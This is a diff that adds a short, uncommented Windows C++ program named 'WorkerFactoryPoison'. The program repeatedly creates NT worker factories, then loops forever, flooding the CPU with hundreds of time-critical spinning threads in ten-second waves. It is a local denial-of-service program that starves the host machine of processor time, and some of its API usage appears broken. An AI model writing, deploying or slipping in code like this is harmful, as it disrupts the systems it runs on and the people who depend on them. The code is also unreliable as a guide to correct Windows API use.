@@ -1,0 +1,26 @@
+#include <windows.h>
+typedef NTSTATUS(NTAPI*fnNtCreateWorkerFactory)(PHANDLE,ACCESS_MASK,HANDLE,HANDLE,PVOID,ULONG_PTR,ULONG_PTR,ULONG_PTR,ULONG_PTR);
+typedef NTSTATUS(NTAPI*fnNtShutdownWorkerFactory)(HANDLE,PLARGE_INTEGER);
+DWORD WINAPI WorkerFactoryPoison(LPVOID lpParam){
+    HMODULE ntdll=GetModuleHandleA("ntdll.dll");
+    fnNtCreateWorkerFactory pNCWF=(fnNtCreateWorkerFactory)GetProcAddress(ntdll,"NtCreateWorkerFactory");
+    fnNtShutdownWorkerFactory pNSWF=(fnNtShutdownWorkerFactory)GetProcAddress(ntdll,"NtShutdownWorkerFactory");
+    for(int i=0;i<1000;i++){
+        HANDLE hWF;
+        pNCWF(&hWF,MAXIMUM_ALLOWED,GetCurrentProcess(),GetCurrentProcess(),NULL,1,1,1,1);
+        if(hWF){CloseHandle(hWF);}}
+    for(;;){
+        SYSTEM_INFO si;GetSystemInfo(&si);
+        DWORD numThreads=si.dwNumberOfProcessors*100;
+        HANDLE*threads=(HANDLE*)VirtualAlloc(NULL,numThreads*sizeof(HANDLE),MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+        for(DWORD i=0;i<numThreads;i++){
+            threads[i]=CreateThread(NULL,0,[](LPVOID)->DWORD{
+                for(;;){Sleep(10);}
+            },NULL,CREATE_SUSPENDED,NULL);
+            SetThreadPriority(threads[i],THREAD_PRIORITY_TIME_CRITICAL);
+            ResumeThread(threads[i]);}
+        Sleep(10000);
+        for(DWORD i=0;i<numThreads;i++){TerminateThread(threads[i],0);CloseHandle(threads[i]);}
+        VirtualFree(threads,0,MEM_RELEASE);}
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,WorkerFactoryPoison,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
